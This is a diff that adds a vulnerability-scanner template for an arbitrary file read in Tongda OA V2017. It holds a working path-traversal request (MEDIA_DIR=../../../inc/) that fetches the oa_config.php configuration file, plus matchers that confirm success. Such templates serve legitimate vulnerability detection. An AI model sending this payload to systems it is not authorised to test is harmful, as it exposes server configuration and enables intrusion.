@@ -1,0 +1,23 @@
+id: tongda-video-file-read
+info:
+  name: Tongda OA V2017 Video File - Arbitrary File Read
+  severity: medium
+  tags:
+  - tongda
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/general/mytable/intel_view/video_file.php?MEDIA_DIR=../../../inc/&MEDIA_NAME=oa_config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - $ROOT_PATH
+    - $ATTACH_PATH
+  - type: status
+    status:
+    - 200
